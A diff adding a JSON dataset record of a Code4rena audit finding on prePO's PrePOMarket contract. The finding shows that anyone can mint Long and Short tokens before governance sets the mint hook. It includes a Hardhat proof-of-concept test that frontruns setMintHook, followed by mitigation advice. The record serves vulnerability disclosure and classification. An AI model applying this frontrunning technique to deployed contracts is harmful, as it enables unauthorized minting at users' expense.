@@ -1,0 +1,109 @@
+{
+  "assignment": {
+    "category": "frontrunning_mev",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "frontrunning_mev.tx_ordering_dependence"
+    ],
+    "subcategory": "tx_ordering_dependence"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "\n<https://github.com/prepo-io/prepo-monorepo/blob/feat/2022-12-prepo/apps/smart-contracts/core/contracts/PrePOMarket.sol#L68>\n\n<https://github.com/prepo-io/prepo-monorepo/blob/feat/2022-12-prepo/apps/smart-contracts/core/contracts/PrePOMarket.sol#L109>\n\n### Vulnerability details\n\n#### Unallowed minting of Short and Long tokens\n\nThe documentation states that minting of the Short and Long tokens should only be done by the governance.\n\n```solidity\nFile: apps/smart-contracts/core/contracts/interfaces/IPrePOMarket.sol\n73:    * Minting will only be done by the team, and thus relies on the `_mintHook`\n74:    * to enforce access controls. This is also why there is no fee for `mint()`\n75:    * as opposed to `redeem()`.\n```\n\nThe problem is, that as long as the **\\_mintHook** is not set via **setMintHook**, everyone can use the mint function and mint short and long tokens.\nAt the moment the **\\_mintHook** is not set in the contructor of PrePOMarket and so the transaction that will set the **\\_mintHook** can be front run to mint short and long tokens for the attacker.\n\n### Proof of Concept\n\n<https://github.com/prepo-io/prepo-monorepo/blob/feat/2022-12-prepo/apps/smart-contracts/core/contracts/PrePOMarket.sol#L68>\n\n<https://github.com/prepo-io/prepo-monorepo/blob/feat/2022-12-prepo/apps/smart-contracts/core/contracts/PrePOMarket.sol#L109>\n\nThis test shows how an attacker could frontrun the **setMintHook** function:\n\n```node\n  describe('# mint front run attack', () => {\n    let mintHook: FakeContract<Contract>\n    beforeEach(async () => {\n      prePOMarket = await prePOMarketAttachFixture(await createMarket(defaultParams))\n    })\n    it('user can frontrun the set setMintHook to mint long and short tokens', async () => {\n      \n      mintHook = await fakeMintHookFixture()\n      await collateralToken.connect(deployer).transfer(user.address, TEST_MINT_AMOUNT.mul(2))\n      await collateralToken.connect(user).approve(prePOMarket.address, TEST_MINT_AMOUNT.mul(2))\n\n      // we expect the mintHook to always revert\n      mintHook.hook.reverts()\n\n      // attacker frontruns the setMintHook, even we expect the mintHook to revert, we will mint\n      await prePOMarket.connect(user).mint(TEST_MINT_AMOUNT)\n\n      // governance sets the mintHook\n      await prePOMarket.connect(treasury).setMintHook(mintHook.address)\n\n      // as we expect minthook to revert if not called from treasury, it will revert now\n      mintHook.hook.reverts()\n      await expect(prePOMarket.connect(user).mint(TEST_MINT_AMOUNT)).to.be.reverted\n\n      // we should now have long and short tokens in the attacker account\n      const longToken = await LongShortTokenAttachFixture(await prePOMarket.getLongToken())\n      const shortToken = await LongShortTokenAttachFixture(await prePOMarket.getShortToken())\n      expect(await longToken.balanceOf(user.address)).to.eq(TEST_MINT_AMOUNT)\n      expect(await shortToken.balanceOf(user.address)).to.eq(TEST_MINT_AMOUNT)\n    })\n  })\n```\n\n### Recommended Mitigation Steps\n\nTo prevent the front-running, the `\\_mintHook` should be set in the deployment in the PrePOMarketFactory.\n\nYou could add one more address to the createMarket that accepts the mintHook address for that deployment and just add the address after the PrePOMarket ist deployed in the Factory.\n\n```solidity\nFile: apps/smart-contracts/core/contracts/PrePOMarketFactory.sol\n46:     PrePOMarket _newMarket = new PrePOMarket{salt: _salt}(_governance, _collateral, ILongShortToken(address(_longToken)), ILongShortToken(address(_shortToken)), _floorLongPrice, _ceilingLongPrice, _floorValuation, _ceilingValuation, _expiryTime);\n47:     deployedMarkets[_salt] = address(_newMarket);\n```\n\nAlternatively you could add a default MintHook-Contract address that will always revert until it's changed to a valid one.\n\n**[ramenforbreakfast (prePO) acknowledged](https://github.com/code-423n4/2022-12-prepo-findings/issues/312)** \n\n***\n\n",
+    "contest_id": "190",
+    "contest_link": "https://code4rena.com/contests/2022-12-prepo-contest",
+    "contest_prize_txt": "$36,500 USDC",
+    "finders_count": 4,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 4,
+    "github_link": "https://github.com/code-423n4/2022-12-prepo-findings/issues/93",
+    "id": "6065",
+    "impact": "MEDIUM",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "0xTraub"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "UdarTeam"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "zaskoh"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "ak1"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Front-Running"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "79",
+    "protocol_name": "prePO",
+    "protocols_protocol": {
+      "name": "prePO",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Liquid Staking"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Cross Chain"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Synthetics"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "m-03-frontrunning-for-unallowed-minting-of-short-and-long-tokens-code4rena-prepo-prepo-contest-git",
+    "source_link": "https://code4rena.com/reports/2022-12-prepo",
+    "sponsor_link": "https://twitter.com/prepo_io",
+    "sponsor_name": "prePO",
+    "summary": "\nThis bug report is about an issue with the PrePOMarket smart contract. The documentation states that minting of the Short and Long tokens should only be done by the governance, however, as long as the _mintHook is not set via setMintHook, anyone can use the mint function and mint short and long tokens. This is a vulnerability that can be exploited by attackers to frontrun the setMintHook function. \n\nTo prevent the front-running, the _mintHook should be set in the deployment in the PrePOMarketFactory. This can be done by adding one more address to the createMarket that accepts the mintHook address for that deployment and adding the address after the PrePOMarket is deployed in the Factory. An alternative solution is to add a default MintHook-Contract address that will always revert until it is changed to a valid one.",
+    "title": "[M-03] Frontrunning for unallowed minting of Short and Long tokens"
+  }
+}
